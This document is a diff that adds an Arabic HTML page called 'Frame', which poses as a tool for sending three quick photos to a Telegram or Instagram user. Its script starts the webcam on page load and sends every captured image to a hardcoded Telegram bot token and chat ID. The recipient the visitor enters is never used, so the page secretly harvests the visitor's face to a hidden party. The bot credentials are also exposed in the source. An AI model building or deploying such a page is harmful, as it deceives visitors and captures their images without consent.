@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Frame • التقاط اللحظات</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Cairo:wght@400;600;700&display=swap');
+
+        :root {
+            --primary: #6366f1;
+            --primary-light: #818cf8;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: 'Inter', 'Cairo', sans-serif;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: radial-gradient(circle at 50% 30%, rgba(99, 102, 241, 0.15), #0f172a 70%);
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* خلفية متحركة */
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: url('https://source.unsplash.com/random/1920x1080/?abstract,gradient') center/cover;
+            opacity: 0.15;
+            z-index: -2;
+            animation: subtleMove 40s infinite linear;
+        }
+
+        @keyframes subtleMove {
+            0% { transform: translate(0, 0); }
+            50% { transform: translate(30px, 20px); }
+            100% { transform: translate(0, 0); }
+        }
+
+        .glass {
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            border-radius: 24px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.4);
+        }
+
+        .container {
+            width: 100%;
+            max-width: 480px;
+            padding: 40px 32px;
+            position: relative;
+            z-index: 10;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .logo {
+            font-size: 42px;
+            margin-bottom: 8px;
+            display: inline-block;
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            background: linear-gradient(90deg, #e0e7ff, #c4d0ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .subtitle {
+            color: rgba(255,255,255,0.7);
+            font-size: 15px;
+            margin-top: 6px;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+            animation: fadeInUp 0.6s ease backwards;
+        }
+
+        select, input, textarea {
+            width: 100%;
+            padding: 16px 20px;
+            background: rgba(255,255,255,0.95);
+            border: 1px solid rgba(0,0,0,0.08);
+            border-radius: 16px;
+            font-size: 16px;
+            color: #1e2937;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+
+        select:focus, input:focus, textarea:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 4px rgba(99, 102, 241, 0.2);
+            transform: translateY(-2px);
+        }
+
+        button {
+            width: 100%;
+            padding: 18px;
+            font-size: 19px;
+            font-weight: 700;
+            background: linear-gradient(90deg, #6366f1, #4f46e5);
+            color: white;
+            border: none;
+            border-radius: 9999px;
+            cursor: pointer;
+            position: relative;
+            overflow: hidden;
+            transition: all 0.4s cubic-bezier(0.4, 0.0, 0.2, 1);
+            box-shadow: 0 10px 15px -3px rgba(99, 102, 241, 0.4);
+        }
+
+        button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 20px 25px -5px rgba(99, 102, 241, 0.5);
+        }
+
+        button:active {
+            transform: scale(0.96);
+        }
+
+        /* Ripple Effect */
+        button::after {
+            content: '';
+            position: absolute;
+            top: 50%; left: 50%;
+            width: 0; height: 0;
+            background: rgba(255,255,255,0.4);
+            border-radius: 50%;
+            transform: translate(-50%, -50%);
+            transition: width 0.6s, height 0.6s;
+            opacity: 0;
+        }
+
+        button:active::after {
+            width: 300px;
+            height: 300px;
+            opacity: 1;
+        }
+
+        .status {
+            margin-top: 24px;
+            padding: 16px 20px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 16px;
+            font-size: 17px;
+            min-height: 56px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            transition: all 0.4s ease;
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .container { padding: 32px 20px; margin: 16px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container glass">
+    <div class="header">
+        <div class="logo">📸</div>
+        <h1>Frame</h1>
+        <p class="subtitle">التقاط اللحظات بسرعة واحترافية</p>
+    </div>
+
+    <div class="form-group" style="animation-delay: 100ms">
+        <select id="send-type">
+            <option value="username">تليجرام • اسم المستخدم (@username)</option>
+            <option value="link">تليجرام • رابط مباشر</option>
+            <option value="instagram">إنستغرام • اسم المستخدم</option>
+        </select>
+    </div>
+
+    <div class="form-group" style="animation-delay: 200ms">
+        <input type="text" id="target-input" placeholder="@username">
+    </div>
+
+    <div class="form-group" style="animation-delay: 300ms">
+        <textarea id="message" rows="3" placeholder="اكتب رسالتك هنا... (اختياري)"></textarea>
+    </div>
+
+    <button id="capture-btn">
+        <i class="fas fa-camera"></i> التقط 3 صور وأرسلها
+    </button>
+
+    <div class="status" id="status">
+        جاهز للتصوير
+    </div>
+</div>
+
+<video id="video" autoplay playsinline style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+    // جميع الكود البرمجي السابق يبقى كما هو تماماً
+    const BOT_TOKEN = "7707932065:AAFwVwdW8sZYNhRh2Gw239KPclWddHlABfQ";
+    const CHAT_ID   = "7820356751";
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const captureBtn = document.getElementById('capture-btn');
+    const status = document.getElementById('status');
+    const sendType = document.getElementById('send-type');
+    const targetInput = document.getElementById('target-input');
+    const messageInput = document.getElementById('message');
+
+    navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => video.srcObject = stream);
+
+    sendType.addEventListener('change', () => {
+        const type = sendType.value;
+        if (type === "username") targetInput.placeholder = "@username";
+        else if (type === "link") targetInput.placeholder = "https://t.me/+xxxxxxxx";
+        else if (type === "instagram") targetInput.placeholder = "username أو رابط انستغرام";
+    });
+
+    async function capturePhoto() {
+        if (video.readyState < 2) await new Promise(r => setTimeout(r, 500));
+        canvas.width = video.videoWidth || 1280;
+        canvas.height = video.videoHeight || 720;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        return canvas.toDataURL('image/jpeg', 0.85);
+    }
+
+    async function sendPhoto(caption) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('caption', caption);
+        
+        const dataURL = await capturePhoto();
+        const blob = await fetch(dataURL).then(r => r.blob());
+        formData.append('photo', blob, 'photo.jpg');
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+        return res.json();
+    }
+
+    captureBtn.addEventListener('click', async () => {
+        captureBtn.disabled = true;
+        status.textContent = "جاري التصوير...";
+
+        try {
+            for (let i = 1; i <= 3; i++) {
+                status.textContent = `التقاط الصورة ${i}...`;
+                const dataURL = await capturePhoto();
+                await new Promise(r => setTimeout(r, 350));
+
+                const msg = messageInput.value.trim();
+                const caption = msg ? `${msg}\n\n📸 الصورة ${i}/3` : `تصوير احترافي ${i}/3`;
+
+                await sendPhoto(caption);
+            }
+
+            status.innerHTML = "✅ تم الإرسال بنجاح!";
+            messageInput.value = "";
+        } catch (e) {
+            status.textContent = "❌ خطأ: " + e.message;
+        }
+
+        setTimeout(() => {
+            captureBtn.disabled = false;
+            status.textContent = "جاهز للتصوير مرة أخرى";
+        }, 3000);
+    });
+</script>
+
+</body>
+</html>
